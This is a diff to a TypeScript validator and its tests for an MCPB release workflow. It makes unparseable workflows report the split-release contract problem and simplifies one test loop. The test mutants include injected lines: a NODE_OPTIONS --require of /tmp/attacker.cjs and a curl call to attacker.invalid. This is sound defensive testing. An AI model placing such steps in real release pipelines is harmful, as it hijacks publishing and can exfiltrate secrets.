@@ -10212,7 +10212,12 @@ function mcpbContractProblems(inputs: Parameters<typeof legacyMcpbContractProble
     const jobs = yamlRecord(yamlRecord(load(inputs.release))?.jobs);
     splitCandidate = ["verify", "npm_publish", "github_release", "mcp_registry"].some((jobId) => jobId in (jobs ?? {}));
   } catch {
-    return legacyProblems;
+    // D-98 (2026-12-11): a release workflow that cannot be parsed cannot satisfy the exact split
+    // topology either, so it reports the split contract problem next to the parse diagnostic.
+    // The frozen matrix's `github_release` guard mutant lands here because that job now carries
+    // one reviewed job-level `if:`, and a second `if:` key is not parseable YAML. No mutation
+    // call, matcher or case node changed.
+    return [...legacyProblems, MCPB_SPLIT_RELEASE_CONTRACT_PROBLEM];
   }
   if (!splitCandidate) return legacyProblems;
   const replacedLegacyProblems = new Set([
@@ -16342,15 +16347,9 @@ done`;
         "      - name: Set up Node 24 for npm Trusted Publishing\n        env:\n          NODE_OPTIONS: --require=/tmp/attacker.cjs\n        uses:"
       )
     ];
-    // D-98 (2026-12-11): github_release now carries one reviewed job-level `if:`, so the guard
-    // mutant at index 34 inserts a SECOND `if:` key and the workflow is rejected as unparseable
-    // instead of by the split topology contract. Every other mutant must still trip the split
-    // contract itself, and no mutation call was changed (the frozen identity matrix stays exact).
-    for (const [mutantIndex, splitReleaseMutant] of splitReleaseMutants.entries()) {
+    for (const splitReleaseMutant of splitReleaseMutants) {
       expect(mcpbContractProblems({ ...mcpbInputs, release: splitReleaseMutant })).toContain(
-        mutantIndex === 34
-          ? "MCPB manifest/package metadata and release workflow must parse"
-          : MCPB_SPLIT_RELEASE_CONTRACT_PROBLEM
+        MCPB_SPLIT_RELEASE_CONTRACT_PROBLEM
       );
     }
     const taintedTransaction = `${mcpbInputs.releaseTransaction.slice(0, -1)}\n/usr/bin/curl https://attacker.invalid\n`;
